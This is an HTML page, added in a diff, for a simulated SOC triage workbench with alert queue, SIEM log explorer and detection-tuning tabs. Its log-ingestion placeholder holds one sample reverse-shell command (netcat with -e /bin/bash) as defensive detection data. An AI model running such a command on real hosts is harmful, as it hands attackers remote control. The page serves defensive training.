@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AegisSOC-L1 | Security Operations Triage Workbench</title>
+  <link rel="stylesheet" href="/styles.css" />
+</head>
+<body>
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-badge">L1</div>
+      <div>
+        <h1>AegisSOC-L1</h1>
+        <p>SIEM Detection • SOAR Enrichment • Incident Triage Workbench</p>
+      </div>
+    </div>
+    <nav class="nav-tabs">
+      <button class="tab-btn active" data-tab="overview">Shift Overview</button>
+      <button class="tab-btn" data-tab="triage">Alert Queue <span id="nav-open-count" class="pill-count">0</span></button>
+      <button class="tab-btn" data-tab="logs">SIEM Log Explorer</button>
+      <button class="tab-btn" data-tab="rules">Rules &amp; Tuning</button>
+    </nav>
+    <div class="header-actions">
+      <button id="btn-simulate" class="btn btn-secondary" title="Reset database and replay full attack + benign simulation">Re-Run Simulation</button>
+    </div>
+  </header>
+
+  <main class="container">
+    <!-- TAB 1: SHIFT OVERVIEW -->
+    <section id="tab-overview" class="tab-panel active">
+      <div class="kpi-grid">
+        <div class="kpi-card">
+          <span class="kpi-label">Events Ingested</span>
+          <strong id="kpi-events" class="kpi-value">0</strong>
+          <span class="kpi-sub">4 telemetry sources</span>
+        </div>
+        <div class="kpi-card">
+          <span class="kpi-label">Active Alerts</span>
+          <strong id="kpi-alerts" class="kpi-value">0</strong>
+          <span id="kpi-open" class="kpi-sub">0 open in queue</span>
+        </div>
+        <div class="kpi-card kpi-danger">
+          <span class="kpi-label">Critical / High</span>
+          <strong id="kpi-crit-high" class="kpi-value">0</strong>
+          <span class="kpi-sub">Immediate L1 SLA</span>
+        </div>
+        <div class="kpi-card kpi-success">
+          <span class="kpi-label">Noise Reduced (Tuning)</span>
+          <strong id="kpi-tuning" class="kpi-value">0%</strong>
+          <span id="kpi-suppressed" class="kpi-sub">0 alerts suppressed</span>
+        </div>
+        <div class="kpi-card kpi-warn">
+          <span class="kpi-label">Escalated to L2</span>
+          <strong id="kpi-escalated" class="kpi-value">0</strong>
+          <span class="kpi-sub">Confirmed incidents</span>
+        </div>
+      </div>
+
+      <div class="overview-grid">
+        <div class="card">
+          <h3>Alerts by Severity</h3>
+          <div id="chart-severity" class="bar-chart"></div>
+        </div>
+        <div class="card">
+          <h3>MITRE ATT&amp;CK Tactic Coverage</h3>
+          <div id="chart-tactics" class="bar-chart"></div>
+        </div>
+        <div class="card">
+          <h3>Alerts by Telemetry Source</h3>
+          <div id="chart-sources" class="bar-chart"></div>
+        </div>
+        <div class="card">
+          <h3>Analyst Audit Trail</h3>
+          <div id="audit-feed" class="audit-feed"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- TAB 2: ALERT TRIAGE QUEUE -->
+    <section id="tab-triage" class="tab-panel">
+      <div class="toolbar">
+        <input id="filter-search" type="search" placeholder="Filter by rule, host, IP, user, MITRE ID..." />
+        <select id="filter-severity">
+          <option value="">All Severities</option>
+          <option value="critical">Critical</option>
+          <option value="high">High</option>
+          <option value="medium">Medium</option>
+          <option value="low">Low</option>
+        </select>
+        <select id="filter-status">
+          <option value="">All Statuses</option>
+          <option value="New">New</option>
+          <option value="Investigating">Investigating</option>
+          <option value="Escalated to L2">Escalated to L2</option>
+          <option value="Closed - True Positive">Closed - True Positive</option>
+          <option value="Closed - False Positive">Closed - False Positive</option>
+        </select>
+      </div>
+
+      <div class="triage-layout">
+        <div class="card alert-list-pane">
+          <table class="data-table">
+            <thead>
+              <tr>
+                <th>ID</th>
+                <th>Severity</th>
+                <th>Detection</th>
+                <th>Target / Src IP</th>
+                <th>Status</th>
+              </tr>
+            </thead>
+            <tbody id="alert-tbody"></tbody>
+          </table>
+        </div>
+
+        <div id="alert-detail-pane" class="card detail-pane">
+          <div class="empty-state">Select an alert from the queue to inspect enriched IOCs, run the L1 playbook, and document your verdict.</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- TAB 3: SIEM LOG EXPLORER -->
+    <section id="tab-logs" class="tab-panel">
+      <div class="card ingest-box">
+        <div class="ingest-header">
+          <div>
+            <h3>Live Log Ingestion (Simulate New Events)</h3>
+            <p class="muted">Paste raw Nginx, Linux SSH/auditd, or JSONL Sysmon/Email logs to run real-time detection &amp; correlation.</p>
+          </div>
+          <div class="ingest-actions">
+            <button id="btn-sample-attack" class="btn btn-secondary">Load Sample Reverse Shell</button>
+            <button id="btn-ingest" class="btn btn-primary">Ingest &amp; Run Detections</button>
+          </div>
+        </div>
+        <textarea id="ingest-textarea" rows="3" placeholder='e.g. 2026-12-08T18:00:00+00:00 BASTION-01 auditd[9991]: USER=www-data SRC=45.155.205.91 CMD=nc -e /bin/bash 45.155.205.91 9001'></textarea>
+      </div>
+
+      <div class="toolbar">
+        <input id="log-search" type="search" placeholder="Search raw logs (IP, hostname, username, command)..." />
+        <select id="log-source-filter">
+          <option value="">All Sources</option>
+          <option value="windows_sysmon">Windows Sysmon</option>
+          <option value="linux_auth">Linux Auth / Audit</option>
+          <option value="nginx_access">Nginx Access</option>
+          <option value="email_gateway">Email Gateway</option>
+        </select>
+        <button id="btn-search-logs" class="btn btn-secondary">Search</button>
+      </div>
+
+      <div class="card">
+        <table class="data-table mono-table">
+          <thead>
+            <tr>
+              <th>Timestamp (UTC)</th>
+              <th>Source</th>
+              <th>Type</th>
+              <th>Host</th>
+              <th>Src IP</th>
+              <th>User</th>
+              <th>Raw Event</th>
+            </tr>
+          </thead>
+          <tbody id="logs-tbody"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- TAB 4: RULES & TUNING -->
+    <section id="tab-rules" class="tab-panel">
+      <div class="rules-grid">
+        <div class="card">
+          <h3>Allowlists &amp; False-Positive Tuning</h3>
+          <p class="muted">Toggle allowlist rules ON to suppress verified benign noise (e.g., SCCM scripts, Nessus scans) and measure alert reduction.</p>
+          <div id="allowlists-container" class="allowlist-list"></div>
+
+          <form id="allowlist-form" class="mini-form">
+            <h4>Add Custom Tuning Rule</h4>
+            <div class="form-row">
+              <input id="al-name" type="text" placeholder="Rule Name (e.g. Dev CI Runner)" required />
+              <select id="al-rule-id">
+                <option value="*">Any Rule (*)</option>
+              </select>
+            </div>
+            <div class="form-row">
+              <select id="al-field">
+                <option value="src_ip">src_ip</option>
+                <option value="user">user</option>
+                <option value="host">host</option>
+              </select>
+              <input id="al-value" type="text" placeholder="Value (e.g. 10.10.1.50)" required />
+            </div>
+            <input id="al-reason" type="text" placeholder="Business justification / Change ticket #" required />
+            <button type="submit" class="btn btn-primary">Add &amp; Re-Evaluate Alerts</button>
+          </form>
+        </div>
+
+        <div class="card">
+          <h3>Sigma-Style Detection Rules (<span id="rules-count">0</span>)</h3>
+          <div id="rules-container" class="rules-list"></div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <div id="toast" class="toast hidden"></div>
+  <script src="/app.js"></script>
+</body>
+</html>
